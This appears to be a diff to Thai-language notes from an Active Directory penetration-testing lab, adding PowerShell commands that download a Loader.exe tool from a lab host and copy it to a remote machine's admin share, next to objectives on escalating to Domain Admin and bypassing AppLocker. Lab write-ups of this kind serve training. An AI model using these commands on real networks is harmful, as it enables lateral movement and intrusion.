@@ -12,6 +12,15 @@ winrs -r:dcorp-mgmt cmd /c "set username"
 ![[Pasted image 20260824104726.png]]
 เรามีสิทธิ์ remote ไปที่ mgmt
 
+```powershell
+iwr http://172.16.100.68/Loader.exe -OutFile C:\Users\Public\Loader.exe #ci-admin
+```
+
+```powershell
+echo F | xcopy C:\Users\Public\Loader.exe \\dcorp-mgmt\C$\Users\Public\Loader.exe
+```
+	- xcopy ต้องการคำตอบเราเลยต้องใช้ echo F แล้วส่งค่าเข้าไปให้มัน
+
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
